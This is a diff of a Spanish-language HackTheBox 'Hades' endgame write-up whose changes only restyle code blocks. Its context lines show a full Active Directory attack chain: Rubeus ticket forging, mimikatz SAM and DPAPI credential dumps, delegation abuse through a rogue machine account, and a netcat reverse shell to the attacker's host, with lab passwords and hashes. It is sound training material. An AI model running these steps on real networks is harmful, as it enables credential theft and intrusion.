@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -642,7 +641,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">Como vimos en la máquina <a href="/hackthebox/resolute#extra3">resolute</a> el que crackmapexec devuelva <a href="https://github.com/byt3bl33d3r/CrackMapExec/blob/f884fcd84a53fe4f09880ae821653dc92b931db9/cme/protocols/smb.py#L602">Pwn3d!</a> devuelve de los privilegios a nivel de <code class="language-plaintext highlighter-rouge">servicios</code> y no de recursos smb, asi que tiraremos de ahi</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">try</span><span class="p">:
 </span><span class="c1">    # 0xF003F - SC_MANAGER_ALL_ACCESS
     # http://msdn.microsoft.com/en-us/library/windows/desktop/ms685981(v=vs.85).aspx</span><span class="p">
@@ -703,7 +702,7 @@ PS C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Otra forma de conseguir una sesion en <code class="language-plaintext highlighter-rouge">DEV$</code> es usar <code class="language-plaintext highlighter-rouge">Rubeus</code>, nos pasamos a un <code class="language-plaintext highlighter-rouge">windows</code> y en una <code class="language-plaintext highlighter-rouge">powershell</code> indicamos que <code class="language-plaintext highlighter-rouge">redirija</code> todas las peticiones hacia la red <code class="language-plaintext highlighter-rouge">192.168.3.0</code> hacia <code class="language-plaintext highlighter-rouge">192.168.100.85</code> que es el <code class="language-plaintext highlighter-rouge">linux</code> que tiene conexion</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pc1\Desktop> </span><span class="am">route </span><span class="p">add 192.168.3.0 MASK 255.255.255.0 192.168.100.85  
 Correcto
 PS C:\Users\pc1\Desktop></span>
@@ -713,7 +712,7 @@ PS C:\Users\pc1\Desktop></span>
 <a href="/endgames/hades/10.png" target="_blank"><div><p><img src="/endgames/hades/10.png"></p></div></a>
 
 <p class="plain-text">Volviendo al <code class="language-plaintext highlighter-rouge">powershell</code>, con <a href="https://github.com/GhostPack/Rubeus">Rubeus</a> indicaremos el <code class="language-plaintext highlighter-rouge">hash</code> del ordenador <code class="language-plaintext highlighter-rouge">DEV$</code> suplantando al usuario <code class="language-plaintext highlighter-rouge">Administrator</code>, al hacerlo se nos importa un nuevo <code class="language-plaintext highlighter-rouge">ticket</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pc1\Desktop> </span><span class="am">.\Rubeus.exe </span><span class="p">s4u /user:DEV$ /rc4:01300a3009c7ae1af0ea216ebada48ad /impersonateuser:Administrator /altservice:http/dev.htb.local /domain:htb.local /dc:dc1.htb.local /self /ptt  
 
    ______        _
@@ -795,7 +794,7 @@ PS C:\Users\pc1\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Una vez importado, con <code class="language-plaintext highlighter-rouge">Enter-PSSession</code> nos conectamos a <code class="language-plaintext highlighter-rouge">dev.htb.local</code> que se autenticara con el <code class="language-plaintext highlighter-rouge">ticket</code> y conseguimos una <code class="language-plaintext highlighter-rouge">powershell</code> como <code class="language-plaintext highlighter-rouge">Administrator</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\pc1\Desktop> </span><span class="am">Enter-PSSession</span><span class="c1"> -ComputerName </span><span class="p">dev.htb.local  
 [dev.htb.local]: PS C:\Users\Administrator\Documents> </span><span class="am">whoami</span><span class="p">
 htb\administrator
@@ -816,7 +815,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">En la sesión de <code class="language-plaintext highlighter-rouge">Administrator</code> en <code class="language-plaintext highlighter-rouge">dev.htb.local</code> nos copiamos el <code class="language-plaintext highlighter-rouge">mimikatz.exe</code> y lo usamos para dumpear la <code class="language-plaintext highlighter-rouge">sam</code> del equipo para poder ver los <code class="language-plaintext highlighter-rouge">hashes</code> NTLM</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">[dev.htb.local]: PS C:\Users\Administrator\Documents> </span><span class="am">cp</span><span class="p"> \\10.10.14.10\user\mimikatz.exe .
 [dev.htb.local]: PS C:\Users\Administrator\Documents> </span><span class="am">.\mimikatz.exe </span><span class="az">'token::elevate' 'lsadump::sam' </span><span class="p">exit
 
@@ -921,7 +920,7 @@ PS C:\Users\Administrator\Documents></span>
 <h4 class="post-title">HADES{V5C_r3ve4L_DPaP1_s3cret5}</h4><br>
 
 <p class="plain-text">Listando las copias <code class="language-plaintext highlighter-rouge">shadow</code> con vssadmin, encontramos una para <code class="language-plaintext highlighter-rouge">dev.htb.local</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">vssadmin </span><span class="p">list shadows
 vssadmin 1.1 - Volume Shadow Copy Service administrative command-line tool
 (C) Copyright 2001-2013 Microsoft Corp.
@@ -941,14 +940,14 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para hacerlo mas accesible crearemos un <code class="language-plaintext highlighter-rouge">link</code> de la ruta con la copia para poder <code class="language-plaintext highlighter-rouge">acceder</code> a ella desde el directorio <code class="language-plaintext highlighter-rouge">C:\VSS</code> que es un nombre un poco mas corto</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">cmd </span><span class="p">/c mklink /d C:\VSS \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\  
 symbolic link created for C:\VSS <<===>> \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Usaremos de nuevo <code class="language-plaintext highlighter-rouge">mimikatz</code> que subimos de antes para dumpear la <code class="language-plaintext highlighter-rouge">sam</code> pero esta vez de la <code class="language-plaintext highlighter-rouge">copia</code>, para eso le pasaremos la ruta absoluta del system y de la sam</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">.\mimikatz.exe </span><span class="az">'lsadump::sam /system:C:\VSS\Windows\System32\config\SYSTEM /sam:C:\VSS\Windows\System32\config\SAM' </span><span class="p">exit  
 
   .#####.   mimikatz 2.2.0 (x64) #18362 Feb 29 2020 11:13:36
@@ -1023,7 +1022,7 @@ Session completed.</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Listando las <code class="language-plaintext highlighter-rouge">credenciales</code> en el directorio de <code class="language-plaintext highlighter-rouge">Administrator</code> logramos encontrar 2</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">dir </span><span class="p">C:\VSS\Users\Administrator\AppData\Roaming\Microsoft\Credentials </span><span class="c1">-force</span><span class="p">  
 
     Directory: C:\VSS\Users\Administrator\AppData\Roaming\Microsoft\Credentials
@@ -1037,7 +1036,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para decifrar las credenciales <code class="language-plaintext highlighter-rouge">dpapi</code> necesitaremos descargar las <code class="language-plaintext highlighter-rouge">masterkeys</code> que se encuentran en <code class="language-plaintext highlighter-rouge">Protect</code> dentro de la carpeta que tiene el nombre del <code class="language-plaintext highlighter-rouge">SID</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">dir </span><span class="p">C:\VSS\Users\Administrator\AppData\Roaming\Microsoft\Protect  
 
     Directory: C:\VSS\Users\Administrator\AppData\Roaming\Microsoft\Protect
@@ -1073,7 +1072,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora copiamos las credenciales <code class="language-plaintext highlighter-rouge">dpapi</code> y las <code class="language-plaintext highlighter-rouge">masterkeys</code> a el recurso <code class="language-plaintext highlighter-rouge">smb</code> creado</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">cp </span><span class="p">C:\VSS\Users\Administrator\AppData\Roaming\Microsoft\Credentials\1A2572C793495F694F64823A392D4718 \\10.10.14.10\user\1A2572C793495F694F64823A392D4718
 PS C:\Users\Administrator\Documents> </span><span class="am">cp </span><span class="p">C:\VSS\Users\Administrator\AppData\Roaming\Microsoft\Credentials\4A2EEB30EFC7958491B6578D9948EC7F \\10.10.14.10\user\4A2EEB30EFC7958491B6578D9948EC7F
 PS C:\Users\Administrator\Documents> </span><span class="am">cp </span><span class="p">C:\VSS\Users\Administrator\AppData\Roaming\Microsoft\Protect\S-1-5-21-4124311166-4116374192-336467615-500\87790867-a883-4a2d-a467-019c315e1104 \\10.10.14.10\user\87790867-a883-4a2d-a467-019c315e1104  
@@ -1082,7 +1081,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciaremos ingresando la <code class="language-plaintext highlighter-rouge">masterkey</code> indicando el <code class="language-plaintext highlighter-rouge">SID</code> que hemos visto de antes y tambien la <code class="language-plaintext highlighter-rouge">contraseña</code> de Administrator que hemos conseguido y decifrado con john</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">mimikatz # dpapi::masterkey /in:87790867-a883-4a2d-a467-019c315e1104 /sid:S-1-5-21-4124311166-4116374192-336467615-500 /password:./*40ra26AZ
 **MASTERKEYS**
   dwVersion          : 00000002 - 2
@@ -1126,7 +1125,7 @@ mimikatz #</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al hacer esto <code class="language-plaintext highlighter-rouge">mimikatz</code> guardara la <code class="language-plaintext highlighter-rouge">masterkey</code> y la credencial <code class="language-plaintext highlighter-rouge">dpapi</code> en <code class="language-plaintext highlighter-rouge">cache</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">mimikatz # dpapi::cache
 
 CREDENTIALS cache
@@ -1144,7 +1143,7 @@ mimikatz #</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Después simplemente podemos pasarle la <code class="language-plaintext highlighter-rouge">primera</code> de ambas <code class="language-plaintext highlighter-rouge">credenciales</code> <code class="language-plaintext highlighter-rouge">dpapi</code> para decifrarlas, esta tiene como <code class="language-plaintext highlighter-rouge">target</code> la <code class="language-plaintext highlighter-rouge">flag</code> y como contenido su valor</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">mimikatz # dpapi::cred /in:1A2572C793495F694F64823A392D4718
 **BLOB**
   dwVersion          : 00000001 - 1
@@ -1202,7 +1201,7 @@ mimikatz #</span>
 <h4 class="post-title">HADES{From_RBCD_To_p4s5word_v@Ult}</h4><br>
 
 <p class="plain-text">La otra credencial <code class="language-plaintext highlighter-rouge">dpapi</code> nos muestra como username el usuario <code class="language-plaintext highlighter-rouge">test-svc</code> a nivel de dominio y como contenido de la <code class="language-plaintext highlighter-rouge">credencial</code> encontramos su <code class="language-plaintext highlighter-rouge">contraseña</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">mimikatz # dpapi::cred /in:4A2EEB30EFC7958491B6578D9948EC7F
 **BLOB**
   dwVersion          : 00000001 - 1
@@ -1262,7 +1261,7 @@ mimikatz #</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para enumerar privilegios e información del <code class="language-plaintext highlighter-rouge">dominio</code> iniciaremos por subir el modulo <a href="https://github.com/BloodHoundAD/BloodHound/blob/master/Collectors/SharpHound.ps1">SharpHound.ps1</a> usando la función <code class="language-plaintext highlighter-rouge">upload</code> que viene incluida en <code class="language-plaintext highlighter-rouge">evil-winrm</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">upload </span><span class="p">SharpHound.ps1
 </span><span class="az">
 Info: Uploading SharpHound.ps1 to C:\Users\Administrator\Documents\SharpHound.ps1  
@@ -1281,14 +1280,14 @@ PS C:\Users\Administrator\Documents></span>
 </span><span class="az">LDAP        </span><span class="p">dc1.htb.local   389    DC1              </span><span class="ve">[+] </span><span class="p">htb.local\test-svc:T3st-S3v!ce-F0r-Pr0d</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Import-Module </span><span class="p">.\SharpHound.ps1
 PS C:\Users\Administrator\Documents> </span><span class="am">Invoke-Bloodhound </span><span class="c1">-CollectionMethod </span><span class="p">All </span><span class="c1">-Domain </span><span class="p">htb.local </span><span class="c1">-LdapUser </span><span class="az">'test-svc' </span><span class="c1">-LdapPassword </span><span class="az">'T3st-S3v!ce-F0r-Pr0d'</span><span class="p">  
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutarlo nos creara un <code class="language-plaintext highlighter-rouge">zip</code> con toda la inforamción del <code class="language-plaintext highlighter-rouge">dominio</code>, podemos simplemente descargarlo con la función <code class="language-plaintext highlighter-rouge">download</code> de <code class="language-plaintext highlighter-rouge">evil-winrm</code> como <code class="language-plaintext highlighter-rouge">BH.zip</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\Administrator\Documents
@@ -1312,7 +1311,7 @@ PS C:\Users\Administrator\Documents></span>
 <a href="/endgames/hades/13.png" target="_blank"><div><p><img src="/endgames/hades/13.png"></p></div></a>
 
 <p class="plain-text">Para <code class="language-plaintext highlighter-rouge">explotarlo</code> necesitaremos algunas cosas iniciando por los modulos <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView</a> y <a href="https://github.com/Kevin-Robertson/Powermad/blob/master/Powermad.ps1">Powermad</a>, además de <a href="https://github.com/GhostPack/Rubeus">Rubeus</a> para solicitar e importar un <code class="language-plaintext highlighter-rouge">ticket</code> al final</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">upload </span><span class="p">PowerView.ps1
 </span><span class="az">
 Info: Uploading PowerView.ps1 to C:\Users\Administrator\Documents\PowerView.ps1
@@ -1341,7 +1340,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo la <code class="language-plaintext highlighter-rouge">operacion</code> que necesitamos hacer es necesario ejecutarla como el usuario <code class="language-plaintext highlighter-rouge">nt authority\system</code> asi que subimos un par de <a href="https://github.com/mkellerman/Invoke-CommandAs">modulos</a> y el <code class="language-plaintext highlighter-rouge">netcat.exe</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">upload </span><span class="p">Invoke-CommandAs.ps1
 </span><span class="az">
 Info: Uploading Invoke-CommandAs.ps1 to C:\Users\Administrator\Documents\Invoke-CommandAs.ps1
@@ -1370,7 +1369,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Importamos ambos <code class="language-plaintext highlighter-rouge">modulos</code> y usando el <code class="language-plaintext highlighter-rouge">netcat</code> nos enviamos una <code class="language-plaintext highlighter-rouge">powershell</code> a nuestro host pero como el usuario <code class="language-plaintext highlighter-rouge">nt authority\system</code> con el parametro <code class="language-plaintext highlighter-rouge">AsSystem</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Import-Module</span><span class="p"> .\Invoke-CommandAs.ps1
 PS C:\Users\Administrator\Documents> </span><span class="am">Import-Module</span><span class="p"> .\Invoke-ScheduledTask.ps1
 PS C:\Users\Administrator\Documents> </span><span class="am">Invoke-CommandAs </span><span class="c1">-ScriptBlock </span><span class="p">{ </span><span class="am">C:\Users\Administrator\Documents\netcat.exe</span><span class="c1"> -e </span><span class="p">powershell.exe 10.10.14.10 443 } </span><span class="c1">-AsSystem</span><span class="p">  
@@ -1390,28 +1389,28 @@ PS C:\Windows\system32></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Deste esta <code class="language-plaintext highlighter-rouge">shell</code> ahora si importamos ambos <code class="language-plaintext highlighter-rouge">modulos</code> que subimos de antes</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Import-Module </span><span class="p">.\Powermad.ps1
 PS C:\Users\Administrator\Documents> </span><span class="am">Import-Module </span><span class="p">.\PowerView.ps1  
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora definimos las <code class="language-plaintext highlighter-rouge">credenciales</code> del usuario <code class="language-plaintext highlighter-rouge">test-svc</code> que tiene el <code class="language-plaintext highlighter-rouge">privilegio</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'T3st-S3v!ce-F0r-Pr0d' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\Administrator\Documents> </span><span class="ve">$Cred </span><span class="c1">=</span><span class="am"> New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'htb.local\test-svc'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora añadimos una <code class="language-plaintext highlighter-rouge">nueva</code> cuenta de <code class="language-plaintext highlighter-rouge">equipo</code> en este caos identificada con el nombre <code class="language-plaintext highlighter-rouge">attackersystem</code> y una contraseña sencilla de recordar como lo es <code class="language-plaintext highlighter-rouge">123456</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">New-MachineAccount </span><span class="c1">-MachineAccount </span><span class="p">attackersystem </span><span class="c1">-Password </span><span class="p">$(</span><span class="am">ConvertTo-SecureString </span><span class="az">'123456' </span><span class="c1">-AsPlainText </span><span class="c1">-Force</span><span class="p">) </span><span class="c1">-Credential </span><span class="ve">$Cred</span><span class="p">  
 [+] Machine account attackersystem added
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Seguimos los pasos que nos indica <code class="language-plaintext highlighter-rouge">bloodhound</code> en el apartado <code class="language-plaintext highlighter-rouge">Help</code> de GenericAll para obtener la variable <code class="language-plaintext highlighter-rouge">$SDBytes</code> del equipo <code class="language-plaintext highlighter-rouge">attackersystem</code> que hemos creado</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="ve">$ComputerSid </span><span class="c1">= </span><span class="am">Get-DomainComputer </span><span class="p">attackersystem </span><span class="c1">-Properties </span><span class="p">objectsid </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="p">| </span><span class="am">Select </span><span class="c1">-Expand </span><span class="p">objectsid
 PS C:\Users\Administrator\Documents> </span><span class="ve">$SD </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">Security.AccessControl.RawSecurityDescriptor </span><span class="c1">-ArgumentList </span><span class="az">"O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;</span><span class="p">$(</span><span class="ve">$ComputerSid</span><span class="p">)</span><span class="az">)"</span><span class="p">  
 PS C:\Users\Administrator\Documents> </span><span class="ve">$SDBytes </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">byte[] (</span><span class="ve">$SD</span><span class="p">.BinaryLength)
@@ -1420,7 +1419,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente seteamos el <code class="language-plaintext highlighter-rouge">objeto</code> hacia el equipo <code class="language-plaintext highlighter-rouge">WEB</code> donde tenemos los privilegios</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Get-DomainComputer </span><span class="p">WEB </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="p">| </span><span class="am">Set-DomainObject </span><span class="c1">-Set </span><span class="p">@{</span><span class="az">'msDS-AllowedToActOnBehalfOfOtherIdentity'</span><span class="c1">=</span><span class="ve">$SDBytes</span><span class="p">} </span><span class="c1">-Credential </span><span class="ve">$Cred</span><span class="p">  
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
@@ -1443,7 +1442,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">Con <code class="language-plaintext highlighter-rouge">Rubeus.exe</code> podemos convertir la contraseña <code class="language-plaintext highlighter-rouge">123456</code> que seteamos a un <code class="language-plaintext highlighter-rouge">hash</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">.\Rubeus.exe </span><span class="p">hash /password:123456 /user:attackersystem$ /domain:htb.local  
 
    ______        _
@@ -1470,7 +1469,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Usando ese hash para el equipo <code class="language-plaintext highlighter-rouge">attackersystem$</code> en el dominio htb.local intentamos obtener un <code class="language-plaintext highlighter-rouge">ticket</code> suplantando a <code class="language-plaintext highlighter-rouge">Administrator</code>, sin embargo nos devuelve error</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">.\Rubeus.exe </span><span class="p">s4u /user:attackersystem$ /rc4:32ED87BDB5FDC5E9CBA88547376818D4 /impersonateuser:Administrator /msdsspn:http/web.htb.local /domain:htb.local /ptt  
 
    ______        _
@@ -1561,7 +1560,7 @@ PS C:\Users\Administrator\Documents></span>
 <a href="/endgames/hades/14.png" target="_blank"><div><p><img src="/endgames/hades/14.png"></p></div></a>
 
 <p class="plain-text">Al probar de nuevo crear el <code class="language-plaintext highlighter-rouge">ticket</code> pero esta vez suplantando al usuario <code class="language-plaintext highlighter-rouge">lee</code> nos logra generar un ticket e <code class="language-plaintext highlighter-rouge">importarlo</code> que nos servira para acceder a <code class="language-plaintext highlighter-rouge">web.htb.local</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">.\Rubeus.exe </span><span class="p">s4u /user:attackersystem$ /rc4:32ED87BDB5FDC5E9CBA88547376818D4 /impersonateuser:lee /msdsspn:http/web.htb.local /domain:htb.local /ptt  
    ______        _
   (_____ \      | |
@@ -1691,7 +1690,7 @@ PS C:\Users\Administrator\Documents></span>
 <a href="/endgames/hades/6.png" target="_blank"><div><p><img src="/endgames/hades/6.png"></p></div></a>
 
 <p class="plain-text">Sin embargo al hacerlo desde la <code class="language-plaintext highlighter-rouge">powershell</code> donde esta importado nuestro <code class="language-plaintext highlighter-rouge">ticket</code>, este se <code class="language-plaintext highlighter-rouge">autenticara</code> a la web con el y ahora nos devuelve un codigo de estado <code class="language-plaintext highlighter-rouge">200</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Invoke-WebRequest </span><span class="c1">-UseBasicParsing -UseDefaultCredentials </span><span class="p">http://web.htb.local | </span><span class="am">Select </span><span class="p">StatusCode  
 
 StatusCode
@@ -1702,7 +1701,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos hacer una <code class="language-plaintext highlighter-rouge">petición</code> a el y guardar el contenido en un archivo <code class="language-plaintext highlighter-rouge">output.html</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">Invoke-WebRequest </span><span class="c1">-UseBasicParsing -UseDefaultCredentials -Uri </span><span class="p">http://web.htb.local </span><span class="c1">-OutFile </span><span class="p">output.html  
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
@@ -1720,7 +1719,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 [*] Config file parsed</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Administrator\Documents> </span><span class="am">cp </span><span class="p">output.html \\10.10.14.10\user\output.html  
 PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
@@ -1752,7 +1751,7 @@ PS C:\Users\remote_user.HTB\Documents></span>
 <h4 class="post-title">HADES{Why_llmnr_wh3n_y0u_got_adidns}</h4><br>
 
 <p class="plain-text">En el directorio <code class="language-plaintext highlighter-rouge">Program Files</code> podemos encontrar que esta instalado <code class="language-plaintext highlighter-rouge">Wireshark</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Program Files> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Program Files
@@ -1774,7 +1773,7 @@ PS C:\Program Files></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Entramos en el directorio y con <code class="language-plaintext highlighter-rouge">tshark</code> nos ponemos en escucha de cualquier <code class="language-plaintext highlighter-rouge">trafico</code> desde la interfaz <code class="language-plaintext highlighter-rouge">Ethernet0</code>, el output lo guardamos como <code class="language-plaintext highlighter-rouge">capture.pcap</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
